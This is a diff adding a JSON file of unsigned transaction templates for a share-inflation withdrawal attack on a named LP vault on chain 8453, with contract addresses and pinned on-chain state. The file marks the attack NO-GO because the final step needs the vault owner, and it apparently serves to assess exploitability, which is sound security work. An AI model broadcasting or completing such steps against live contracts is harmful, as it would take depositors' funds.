@@ -1,0 +1,27 @@
+{
+  "note": "Unsigned illustrative templates only (NO-GO: owner-only trigger missing). Do not broadcast.",
+  "chain_id": 8453,
+  "contracts": {
+    "LpVault": "0x86F5f2753dAB9a97CCAE9b6F4480eE07cad257d6",
+    "MarketFactory": "0xB86d5c873daaD15817b424f6d55d7641DAbb00E9",
+    "USDC": "0x833589fCD6eDb6E08f4c7C32D4f71b54bdA02913",
+    "stuckMarket": "0x7eE717a18900f7785a81BA7b65Ab0B8e3850292F",
+    "vaultOwnerEOA": "0x3161B79244ca5E128EbfaAE7F4a0B56D35900884"
+  },
+  "preconditions_at_pin_77063942": {
+    "vault_currentNAV": 4409891163,
+    "vault_totalShares": "1809641140840326057072",
+    "queueHead": 8,
+    "withdrawalQueueLength": 9,
+    "stuckMarketState": 2,
+    "ownerTrigger": "ONLY owner EOA 0x3161... can call LpVault.resolveAndCollect(0x7eE7...,1|2) - no permissionless resolve",
+    "attackerCannotTrigger": "resolve() onlyOwner on MarketEngine; collect() reverts MarketNotWithdrawable state=2; processQueue blocked at queueHead 8"
+  },
+  "templates": [
+    {"step": "attacker approve USDC to vault", "to": "0x833589fCD6eDb6E08f4c7C32D4f71b54bdA02913", "function": "approve(address,uint256)", "args": ["0x86F5f2753dAB9a97CCAE9b6F4480eE07cad257d6", "2500000000"]},
+    {"step": "attacker deposit X USDC", "to": "0x86F5f2753dAB9a97CCAE9b6F4480eE07cad257d6", "function": "deposit(uint256)", "args": ["2500000000"]},
+    {"step": "wait minHoldingPeriod=345600s", "condition": "block.timestamp >= depositTimestamp + 345600"},
+    {"step": "attacker requestWithdrawal x5 sequential", "to": "0x86F5f2753dAB9a97CCAE9b6F4480eE07cad257d6", "function": "requestWithdrawal(uint256)", "note": "split attacker shares into 5 chunks; snapshots inflate"},
+    {"step": "BLOCKED: needed trigger by vault owner, not attacker", "to": "0x86F5f2753dAB9a97CCAE9b6F4480eE07cad257d6", "from": "0x3161B79244ca5E128EbfaAE7F4a0B56D35900884", "function": "resolveAndCollect(address,uint8)", "args": ["0x7eE717a18900f7785a81BA7b65Ab0B8e3850292F", "1"]}
+  ]
+}
